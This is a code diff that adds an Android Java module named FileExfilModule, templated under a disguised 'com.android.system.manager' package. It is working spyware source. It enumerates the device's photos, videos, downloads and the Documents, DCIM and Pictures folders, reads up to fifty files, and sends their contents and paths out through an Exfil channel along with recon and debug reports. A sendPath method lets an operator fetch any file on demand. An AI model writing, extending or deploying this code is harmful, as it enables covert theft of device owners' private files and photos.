@@ -1,0 +1,154 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+import android.content.pm.PackageManager;
+import android.database.Cursor;
+import android.net.Uri;
+import android.os.Build;
+import android.os.Environment;
+import android.provider.MediaStore;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import java.io.*;
+import java.util.*;
+
+public class FileExfilModule {
+    private static final long MAX_FILE = 5L * 1024 * 1024;
+    private static final int MAX_FILES = 50;
+
+    public static void sweep(Context ctx) {
+        StringBuilder dbg = new StringBuilder("=== FILE_EXFIL DEBUG ===\n");
+        int count = 0;
+
+        if (Build.VERSION.SDK_INT >= 33) {
+            boolean img = ctx.checkSelfPermission("android.permission.READ_MEDIA_IMAGES") == PackageManager.PERMISSION_GRANTED;
+            boolean vid = ctx.checkSelfPermission("android.permission.READ_MEDIA_VIDEO") == PackageManager.PERMISSION_GRANTED;
+            boolean aud = ctx.checkSelfPermission("android.permission.READ_MEDIA_AUDIO") == PackageManager.PERMISSION_GRANTED;
+            dbg.append("READ_MEDIA_IMAGES=").append(img).append(" VIDEO=").append(vid).append(" AUDIO=").append(aud).append("\n");
+        } else {
+            boolean ext = ctx.checkSelfPermission("android.permission.READ_EXTERNAL_STORAGE") == PackageManager.PERMISSION_GRANTED;
+            dbg.append("READ_EXTERNAL_STORAGE=").append(ext).append("\n");
+        }
+
+        try {
+            int n = scanMediaStore(ctx, MediaStore.Images.Media.EXTERNAL_CONTENT_URI, "images", dbg);
+            count += n;
+        } catch (Exception e) { dbg.append("images err: ").append(e.getMessage()).append("\n"); }
+
+        try {
+            int n = scanMediaStore(ctx, MediaStore.Video.Media.EXTERNAL_CONTENT_URI, "video", dbg);
+            count += n;
+        } catch (Exception e) { dbg.append("video err: ").append(e.getMessage()).append("\n"); }
+
+        if (Build.VERSION.SDK_INT >= 29) {
+            try {
+                int n = scanMediaStore(ctx, MediaStore.Downloads.EXTERNAL_CONTENT_URI, "downloads", dbg);
+                count += n;
+            } catch (Exception e) { dbg.append("downloads err: ").append(e.getMessage()).append("\n"); }
+        }
+
+        try {
+            File ext = Environment.getExternalStorageDirectory();
+            dbg.append("extStorage=").append(ext).append(" exists=").append(ext != null && ext.exists())
+               .append(" read=").append(ext != null && ext.canRead()).append("\n");
+            if (ext != null && ext.exists() && ext.canRead()) {
+                for (String sub : new String[]{"Documents", "Download", "DCIM", "Pictures"}) {
+                    File dir = new File(ext, sub);
+                    if (dir.exists()) {
+                        int n = scanDir(dir, 0);
+                        count += n;
+                        dbg.append("  ").append(sub).append(": ").append(n).append(" files\n");
+                    }
+                }
+            }
+        } catch (Exception e) { dbg.append("ext err: ").append(e.getMessage()).append("\n"); }
+
+        dbg.append("TOTAL SENT: ").append(count).append("\n");
+        Exfil.send("DEBUG", dbg.toString());
+        Exfil.send("RECON", "FILE_EXFIL: sent " + count + " file(s)");
+    }
+
+    private static int scanMediaStore(Context ctx, Uri collection, String label, StringBuilder dbg) {
+        int count = 0;
+        String[] proj = { MediaStore.MediaColumns._ID, MediaStore.MediaColumns.DISPLAY_NAME,
+            MediaStore.MediaColumns.SIZE, MediaStore.MediaColumns.DATA };
+        Cursor c = ctx.getContentResolver().query(collection, proj, null, null, MediaStore.MediaColumns.DATE_MODIFIED + " DESC");
+        if (c == null) { dbg.append(label).append(": cursor null\n"); return 0; }
+        try {
+            dbg.append(label).append(": ").append(c.getCount()).append(" rows\n");
+            int idIdx = c.getColumnIndex(MediaStore.MediaColumns._ID);
+            int nameIdx = c.getColumnIndex(MediaStore.MediaColumns.DISPLAY_NAME);
+            int sizeIdx = c.getColumnIndex(MediaStore.MediaColumns.SIZE);
+            int dataIdx = c.getColumnIndex(MediaStore.MediaColumns.DATA);
+            while (c.moveToNext() && count < MAX_FILES) {
+                try {
+                    String name = c.getString(nameIdx);
+                    long size = c.getLong(sizeIdx);
+                    if (name == null || size > MAX_FILE || size == 0) continue;
+                    String path = dataIdx >= 0 ? c.getString(dataIdx) : name;
+                    Uri uri = Uri.withAppendedPath(collection, String.valueOf(c.getLong(idIdx)));
+                    if (sendUri(ctx, uri, path != null ? path : name)) count++;
+                } catch (Exception ignored) {}
+            }
+        } finally { c.close(); }
+        return count;
+    }
+
+    public static void sendPath(String path) {
+        File f = new File(path);
+        if (f.exists() && f.isFile() && f.length() < MAX_FILE) {
+            if (sendFile(f)) Exfil.send("RECON", "FILE_EXFIL: sent " + path);
+            else Exfil.send("RECON", "FILE_EXFIL: failed " + path);
+        } else {
+            Exfil.send("RECON", "FILE_EXFIL: not found or too large: " + path);
+        }
+    }
+
+    private static int scanDir(File dir, int depth) {
+        int count = 0;
+        if (depth > 3 || dir == null) return 0;
+        File[] files = dir.listFiles();
+        if (files == null) return 0;
+        for (File f : files) {
+            if (count >= MAX_FILES) break;
+            if (f.isDirectory() && !f.isHidden()) count += scanDir(f, depth + 1);
+            else if (f.isFile() && f.length() < MAX_FILE && f.length() > 0 && f.canRead()) {
+                if (sendFile(f)) count++;
+            }
+        }
+        return count;
+    }
+
+    private static boolean sendFile(File f) {
+        try {
+            byte[] content = new byte[(int) f.length()];
+            try (FileInputStream fis = new FileInputStream(f)) { fis.read(content); }
+            sendTagged(f.getAbsolutePath(), content);
+            return true;
+        } catch (Exception e) { return false; }
+    }
+
+    private static boolean sendUri(Context ctx, Uri uri, String name) {
+        try {
+            InputStream is = ctx.getContentResolver().openInputStream(uri);
+            if (is == null) return false;
+            ByteArrayOutputStream buf = new ByteArrayOutputStream();
+            byte[] tmp = new byte[8192];
+            int n;
+            while ((n = is.read(tmp)) > 0) buf.write(tmp, 0, n);
+            is.close();
+            byte[] content = buf.toByteArray();
+            if (content.length > 0 && content.length < MAX_FILE) { sendTagged(name, content); return true; }
+            return false;
+        } catch (Exception e) { return false; }
+    }
+
+    private static void sendTagged(String path, byte[] content) {
+        try {
+            byte[] header = (path + "\n").getBytes("UTF-8");
+            byte[] payload = new byte[header.length + content.length];
+            System.arraycopy(header, 0, payload, 0, header.length);
+            System.arraycopy(content, 0, payload, header.length, content.length);
+            Exfil.send("FILE", payload);
+        } catch (Exception ignored) {}
+    }
+}
